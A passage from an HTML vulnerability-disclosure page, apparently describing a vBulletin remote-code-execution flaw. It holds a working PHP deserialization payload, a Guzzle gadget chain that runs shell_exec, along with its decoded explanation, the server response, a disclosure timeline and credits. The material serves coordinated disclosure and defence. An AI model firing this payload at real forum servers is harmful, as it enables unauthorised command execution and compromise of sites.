+  <span class="hf">--data</span> <span class="hv">&#x27;<span class="hk hp">conversation[attachments][0][settings]</span>=a%3A2%3A%7Bi%3A0%3BO%3A32%3A%22vB_Mail_Transport_PhpMailer_Smtp%22%3A0%3A%7B%7Di%3A1%3BO%3A31%3A%22GuzzleHttp%5CCookie%5CFileCookieJar%22%3A4%3A%7Bs%3A36%3A%22%00GuzzleHttp%5CCookie%5CCookieJar%00cookies%22%3Ba%3A0%3A%7B%7Ds%3A39%3A%22%00GuzzleHttp%5CCookie%5CCookieJar%00strictMode%22%3Bb%3A0%3Bs%3A41%3A%22%00GuzzleHttp%5CCookie%5CFileCookieJar%00filename%22%3BO%3A26%3A%22GuzzleHttp%5CPsr7%5CPumpStream%22%3A5%3A%7Bs%3A34%3A%22%00GuzzleHttp%5CPsr7%5CPumpStream%00source%22%3Ba%3A2%3A%7Bi%3A0%3BO%3A23%3A%22GuzzleHttp%5CHandlerStack%22%3A3%3A%7Bs%3A32%3A%22%00GuzzleHttp%5CHandlerStack%00handler%22%3Bs%3A2%3A%22id%22%3Bs%3A30%3A%22%00GuzzleHttp%5CHandlerStack%00stack%22%3Ba%3A3%3A%7Bi%3A0%3Ba%3A1%3A%7Bi%3A0%3Bs%3A8%3A%22constant%22%3B%7Di%3A1%3Ba%3A1%3A%7Bi%3A0%3Bs%3A13%3A%22base64_encode%22%3B%7Di%3A2%3Ba%3A1%3A%7Bi%3A0%3Bs%3A10%3A%22shell_exec%22%3B%7D%7Ds%3A31%3A%22%00GuzzleHttp%5CHandlerStack%00cached%22%3BN%3B%7Di%3A1%3Bs%3A7%3A%22resolve%22%3B%7Ds%3A32%3A%22%00GuzzleHttp%5CPsr7%5CPumpStream%00size%22%3BN%3Bs%3A35%3A%22%00GuzzleHttp%5CPsr7%5CPumpStream%00tellPos%22%3Bi%3A0%3Bs%3A36%3A%22%00GuzzleHttp%5CPsr7%5CPumpStream%00metadata%22%3BN%3Bs%3A34%3A%22%00GuzzleHttp%5CPsr7%5CPumpStream%00buffer%22%3BO%3A28%3A%22GuzzleHttp%5CPsr7%5CBufferStream%22%3A2%3A%7Bs%3A33%3A%22%00GuzzleHttp%5CPsr7%5CBufferStream%00hwm%22%3Bi%3A16384%3Bs%3A36%3A%22%00GuzzleHttp%5CPsr7%5CBufferStream%00buffer%22%3Bs%3A0%3A%22%22%3B%7D%7Ds%3A52%3A%22%00GuzzleHttp%5CCookie%5CFileCookieJar%00storeSessionCookies%22%3Bb%3A0%3B%7D%7D&#x27;</span></code></pre>
+            <details class="payload">
+              <summary>The payload and the response, explained</summary>
+              <p>Here is the <code>settings</code> value after URL-decoding. <code>\0</code> stands for a NUL byte, which PHP puts in the names of private and protected properties.</p>
+              <pre class="codeblock"><code>a:2:{i:0;O:32:&quot;vB_Mail_Transport_PhpMailer_Smtp&quot;:0:{}i:1;O:31:&quot;GuzzleHttp\Cookie\FileCookieJar&quot;:4:{s:36:&quot;\0GuzzleHttp\Cookie\CookieJar\0cookies&quot;;a:0:{}s:39:&quot;\0GuzzleHttp\Cookie\CookieJar\0strictMode&quot;;b:0;s:41:&quot;\0GuzzleHttp\Cookie\FileCookieJar\0filename&quot;;O:26:&quot;GuzzleHttp\Psr7\PumpStream&quot;:5:{s:34:&quot;\0GuzzleHttp\Psr7\PumpStream\0source&quot;;a:2:{i:0;O:23:&quot;GuzzleHttp\HandlerStack&quot;:3:{s:32:&quot;\0GuzzleHttp\HandlerStack\0handler&quot;;s:2:&quot;id&quot;;s:30:&quot;\0GuzzleHttp\HandlerStack\0stack&quot;;a:3:{i:0;a:1:{i:0;s:8:&quot;constant&quot;;}i:1;a:1:{i:0;s:13:&quot;base64_encode&quot;;}i:2;a:1:{i:0;s:10:&quot;shell_exec&quot;;}}s:31:&quot;\0GuzzleHttp\HandlerStack\0cached&quot;;N;}i:1;s:7:&quot;resolve&quot;;}s:32:&quot;\0GuzzleHttp\Psr7\PumpStream\0size&quot;;N;s:35:&quot;\0GuzzleHttp\Psr7\PumpStream\0tellPos&quot;;i:0;s:36:&quot;\0GuzzleHttp\Psr7\PumpStream\0metadata&quot;;N;s:34:&quot;\0GuzzleHttp\Psr7\PumpStream\0buffer&quot;;O:28:&quot;GuzzleHttp\Psr7\BufferStream&quot;:2:{s:33:&quot;\0GuzzleHttp\Psr7\BufferStream\0hwm&quot;;i:16384;s:36:&quot;\0GuzzleHttp\Psr7\BufferStream\0buffer&quot;;s:0:&quot;&quot;;}}s:52:&quot;\0GuzzleHttp\Cookie\FileCookieJar\0storeSessionCookies&quot;;b:0;}}</code></pre>
+              <p>It is an array of two objects:</p>
+              <ul>
+                <li><strong>Object 0</strong>, <code>vB_Mail_Transport_PhpMailer_Smtp</code>, does nothing by itself. Creating it makes vBulletin's autoloader load the Guzzle library, so the classes in object 1 exist.</li>
+                <li><strong>Object 1</strong>, <code>FileCookieJar</code>, is the gadget chain. When PHP destroys it, it ends up in <code>HandlerStack::resolve()</code>, which passes the <code>handler</code> value (<code>"id"</code>) through each function in <code>stack</code>.</li>
+                <li><code>stack</code> runs from last to first, so the server runs <code>constant(base64_encode(shell_exec("id")))</code>: run <code>id</code>, base64-encode the output, then look up a PHP constant with that name.</li>
+              </ul>
+              <p>No constant has that name, so PHP throws an error that contains it. vBulletin sends the error back in its JSON response:</p>
+              <pre class="codeblock"><code>{&quot;errors&quot;:[[&quot;unexpected_error&quot;,&quot;Undefined constant \&quot;dWlkPTMzKHd3dy1kYXRhKSBnaWQ9MzMod3d3LWRhdGEpIGdyb3Vwcz0zMyh3d3ctZGF0YSkK\&quot;&quot;]]}</code></pre>
+              <p>Decode the base64 to read the command output:</p>
+              <pre class="codeblock"><code>$ echo dWlkPTMzKHd3dy1kYXRhKSBnaWQ9MzMod3d3LWRhdGEpIGdyb3Vwcz0zMyh3d3ctZGF0YSkK | base64 -d
+uid=33(www-data) gid=33(www-data) groups=33(www-data)</code></pre>
+            </details>
+          </div>
+        </div>
+      </section>
+
+      <section id="others" class="module">
+        <div class="module-head"><h2>Other vulnerabilities found</h2></div>
+        <div class="module-body flush">
+          <div class="pad">
+            <p>Researching vBulletin2Shell turned up 6 more vulnerabilities in vBulletin. All were reported privately to vBulletin. Details stay private until each one is fixed.</p>
+          </div>
+          <div class="table-scroll">
+            <table>
+              <thead><tr><th>Vulnerability</th><th>CVSS</th><th>Status</th></tr></thead>
+              <tbody>
+                <tr><td><span class="redact" style="width:15em" title="Redacted until fixed"><span class="sr">Redacted until fixed</span></span></td><td><span class="redact" style="width:6em" title="Redacted until fixed"><span class="sr">Redacted until fixed</span></span></td><td><span class="st unk">Reported</span></td></tr>
+                <tr><td><span class="redact" style="width:15em" title="Redacted until fixed"><span class="sr">Redacted until fixed</span></span></td><td><span class="redact" style="width:6em" title="Redacted until fixed"><span class="sr">Redacted until fixed</span></span></td><td><span class="st unk">Reported</span></td></tr>
+                <tr><td><span class="redact" style="width:15em" title="Redacted until fixed"><span class="sr">Redacted until fixed</span></span></td><td><span class="redact" style="width:6em" title="Redacted until fixed"><span class="sr">Redacted until fixed</span></span></td><td><span class="st unk">Reported</span></td></tr>
+                <tr><td><span class="redact" style="width:15em" title="Redacted until fixed"><span class="sr">Redacted until fixed</span></span></td><td><span class="redact" style="width:6em" title="Redacted until fixed"><span class="sr">Redacted until fixed</span></span></td><td><span class="st unk">Reported</span></td></tr>
+                <tr><td>Unauthenticated disclosure of all private messages via Broken Access Control<span class="cve">CVE-2026-137328</span></td><td><span class="st sev-h">7.5 High</span></td><td><span class="st ok">Patched 19 Nov</span></td></tr>
+                <tr><td>Unauthenticated disclosure of search results, including private messages, via IDOR<span class="cve">CVE-2026-137329</span></td><td><span class="st sev-m">6.5 Medium</span></td><td><span class="st ok">Patched 19 Nov</span></td></tr>
+              </tbody>
+            </table>
+          </div>
+        </div>
+      </section>
+
+    </main>
+
+    <div class="side">
+
+      <section id="timeline" class="module">
+        <div class="module-head"><h2>Timeline</h2></div>
+        <div class="module-body">
+          <ol class="timeline">
+            <li><span class="when">13 Nov 2026</span><span>Reported privately to vBulletin</span></li>
+            <li><span class="when">19 Nov 2026</span><span><a href="https://forum.vbulletin.com/forum/vbulletin-announcements/vbulletin-announcements_aa/4513670-security-patch-released-for-self-hosted-vbulletin-6-2-4-6-2-3-and-6-2-2" rel="noopener">Security patch</a> released</span></li>
+            <li><span class="when">24 Nov 2026</span><span>CVE IDs requested from VulnCheck</span></li>
+            <li><span class="when">26 Nov 2026</span><span><a href="https://nvd.nist.gov/vuln/detail/CVE-2026-137330" rel="noopener">CVE-2026-137330</a> reserved</span></li>
+            <li><span class="when">1 Dec 2026</span><span>Public disclosure</span></li>
+          </ol>
+        </div>
+      </section>
+
+      <section id="credit" class="module">
+        <div class="module-head"><h2>Credit</h2></div>
+        <div class="module-body">
+          <p class="byline">Duarte Santos
+            <span class="social">
+              <a href="https://duartecsantos.github.io/" rel="noopener" aria-label="Duarte Santos's website" title="Website"><svg viewBox="0 0 24 24" aria-hidden="true"><g fill="none" stroke="currentColor" stroke-width="2"><circle cx="12" cy="12" r="10"/><path d="M2 12h20M12 2c2.7 2.8 4 6.1 4 10s-1.3 7.2-4 10c-2.7-2.8-4-6.1-4-10s1.3-7.2 4-10z"/></g></svg></a>
+              <a href="https://www.linkedin.com/in/duartecsantos/" rel="noopener" aria-label="Duarte Santos on LinkedIn" title="LinkedIn"><svg viewBox="0 0 24 24" aria-hidden="true"><path d="M20.45 20.45h-3.55v-5.57c0-1.33-.03-3.04-1.85-3.04-1.85 0-2.14 1.45-2.14 2.94v5.67H9.35V9h3.41v1.56h.05c.48-.9 1.64-1.85 3.37-1.85 3.6 0 4.27 2.37 4.27 5.46v6.28zM5.34 7.43a2.06 2.06 0 1 1 0-4.13 2.06 2.06 0 0 1 0 4.13zm1.78 13.02H3.56V9h3.56v11.45zM22.22 0H1.77C.79 0 0 .77 0 1.73v20.54C0 23.23.79 24 1.77 24h20.45c.98 0 1.78-.77 1.78-1.73V1.73C24 .77 23.2 0 22.22 0z"/></svg></a>
+              <a href="https://x.com/duartecsantos_" rel="noopener" aria-label="Duarte Santos on X" title="X"><svg viewBox="0 0 24 24" aria-hidden="true"><path d="M18.9 1.15h3.68l-8.04 9.19L24 22.85h-7.41l-5.8-7.58-6.64 7.58H.47l8.6-9.83L0 1.15h7.59l5.24 6.93zm-1.29 19.5h2.04L6.49 3.24H4.3z"/></svg></a>
+            </span>
+          </p>
+        </div>
+      </section>
+
+    </div>
+
+  </div>
+
+  <div class="foot"><a href="#top">Go To Top</a></div>
+
+</div>
+</div>
+
+<footer class="smallprint wrap">
+  <p>Not affiliated with vBulletin. Test only systems you are authorised to test.</p>
+  <p>Last updated: 1 December 2026</p>
+</footer>
+
+<script>
+// Theme toggle. The choice is saved in this browser only.
+(function () {
+  var root = document.documentElement;
+  var btn = document.getElementById("theme-toggle");
+  if (!btn) return;
+  var label = btn.querySelector("span");
+  var meta = document.querySelector('meta[name="theme-color"]');
+
+  function theme() {
+    return root.getAttribute("data-theme") === "dark" ? "dark" : "light";
+  }
+  function paint() {
+    var next = theme() === "dark" ? "light" : "dark";
+    btn.setAttribute("data-next", next);
+    label.textContent = next === "dark" ? "Dark theme" : "Light theme";
+    btn.setAttribute("aria-label", "Switch to the " + next + " theme");
+    if (meta) meta.setAttribute("content", next === "dark" ? "#eceaea" : "#2c2a22");
+  }
+  btn.addEventListener("click", function () {
+    var next = theme() === "dark" ? "light" : "dark";
+    root.setAttribute("data-theme", next);
+    try { localStorage.setItem("vb2sh-theme", next); } catch (e) {}
+    paint();
+  });
+  btn.hidden = false;
+  paint();
+})();
+
+// Tab bar: mark the tab of the section being read.
+(function () {
+  var bar = document.getElementById("tabbar");
+  if (!bar) return;
+  var tabs = Array.prototype.slice.call(bar.querySelectorAll("a[href^='#']"));
+  var targets = tabs.map(function (a) { return document.getElementById(a.getAttribute("href").slice(1)); });
+  var wide = window.matchMedia ? window.matchMedia("(min-width: 900px)") : null;
+  var current = tabs[0];
+  var queued = false;
+  // a sidebar tab the reader picked; scrolling cannot mark it, so it stays marked until they scroll
+  var pinned = null;
+  var settling = 0; // timer that runs while the click's own scroll is still moving
+
+  function isSide(a) { return a.hasAttribute("data-side") && wide && wide.matches; }
+
+  function mark() {
+    queued = false;
+    var box = bar.getBoundingClientRect();
+    bar.classList.toggle("stuck", box.top <= 0 && window.pageYOffset > 0);
+    if (pinned && isSide(pinned)) { setCurrent(pinned); return; }
+    pinned = null;
+    var line = Math.max(box.bottom, 0) + 28;
+    var atEnd = window.innerHeight + window.pageYOffset >= document.documentElement.scrollHeight - 2;
+    var pick = null;
+    var pickTop = -Infinity;
+    tabs.forEach(function (a, i) {
+      var el = targets[i];
+      if (!el) return;
+      // In the two-column layout the sidebar sits beside the main column, so its sections are not tracked.
+      if (isSide(a)) return;
+      var top = el.getBoundingClientRect().top;
+      if (atEnd || top <= line) {
+        if (top > pickTop) { pickTop = top; pick = a; }
+      }
+    });
+    setCurrent(pick || tabs[0]);
+  }
+  function setCurrent(pick) {
+    if (pick === current) return;
+    current.classList.remove("current");
+    current.removeAttribute("aria-current");
+    pick.classList.add("current");
+    pick.setAttribute("aria-current", "true");
+    current = pick;
+    // keep the current tab in view when the bar scrolls sideways on a narrow screen
+    var left = pick.offsetLeft;
+    var right = left + pick.offsetWidth;
+    if (left < bar.scrollLeft) bar.scrollLeft = left - 12;
+    else if (right > bar.scrollLeft + bar.clientWidth) bar.scrollLeft = right - bar.clientWidth + 12;
+  }
+  function queue() {
+    if (queued) return;
+    queued = true;
+    window.requestAnimationFrame(mark);
+  }
+  function unpin() {
+    if (!pinned) return;
+    pinned = null;
+    queue();
+  }
+  function settle() {
+    clearTimeout(settling);
+    settling = setTimeout(function () { settling = 0; }, 150);
+  }
+  function pin(a) {
+    pinned = isSide(a) ? a : null;
+    settle();
+    queue();
+  }
+  tabs.forEach(function (a) {
+    a.addEventListener("click", function () { pin(a); });
+    if (a.getAttribute("href") === window.location.hash) pin(a);
+  });
+  // the reader's own scrolling unpins; the scroll that the click starts does not
+  window.addEventListener("wheel", unpin, { passive: true });
+  window.addEventListener("touchmove", unpin, { passive: true });
+  window.addEventListener("scroll", function () {
+    if (pinned) { if (settling) settle(); else unpin(); }
+  }, { passive: true });
+  window.addEventListener("scroll", queue, { passive: true });
+  window.addEventListener("resize", queue);
+  mark();
+})();
+
+// Simulated shell.
+(function () {
+  var term = document.getElementById("term");
+  var row = document.getElementById("term-row");
+  var input = document.getElementById("term-in");
+  if (!term || !row || !input) return;
+
+  var PROMPT = "vb2sh$ ";
+  var past = [];
+  var at = 0;
+
+  function say(text, cls) {
+    var d = document.createElement("div");
+    if (cls) d.className = cls;
+    d.textContent = text;
+    term.insertBefore(d, row);
+  }
+
+  // Canned replies. Nothing here talks to a server.
+  // This is an allowlist: a command runs only if it matches one of these keys exactly, with no arguments.
+  var replies = {
+    help: [
+      "Only these commands work, without arguments:",
+      "  id, whoami        user the commands run as",
+      "  pwd, ls           the web root",
+      "  uname, hostname   server details"
+    ],
+    id: ["uid=33(www-data) gid=33(www-data) groups=33(www-data)"],
+    whoami: ["www-data"],
+    pwd: ["/var/www/html"],
+    ls: ["config.php  core  favicon.ico  fonts  images  includes  index.php  js"],
+    hostname: ["forum.example.com"],
+    uname: ["Linux forum 6.8.0 x86_64 GNU/Linux"]
+  };
+
+  function run(raw) {
+    var cmd = raw.trim();
+    say(PROMPT + raw);
+    if (!cmd) return;
+    past.push(cmd);
+    at = past.length;
+    if (!Object.prototype.hasOwnProperty.call(replies, cmd)) {
+      say("Not available in this simulation. Type help for the allowed commands.", "err");
+      return;
+    }
+    replies[cmd].forEach(function (line) { say(line); });
+  }
+
+  input.addEventListener("keydown", function (e) {
+    if (e.key === "Enter") {
+      run(input.value);
+      input.value = "";
+      term.scrollTop = term.scrollHeight;
+    } else if (e.key === "ArrowUp" && at > 0) {
+      at -= 1;
+      input.value = past[at];
+      e.preventDefault();
+    } else if (e.key === "ArrowDown") {
+      at = Math.min(past.length, at + 1);
+      input.value = past[at] || "";
+      e.preventDefault();
+    }
+  });
+  term.addEventListener("click", function () {
+    if (!String(window.getSelection())) input.focus({ preventScroll: true });
+  });
+})();
+</script>
+</body>
+</html>
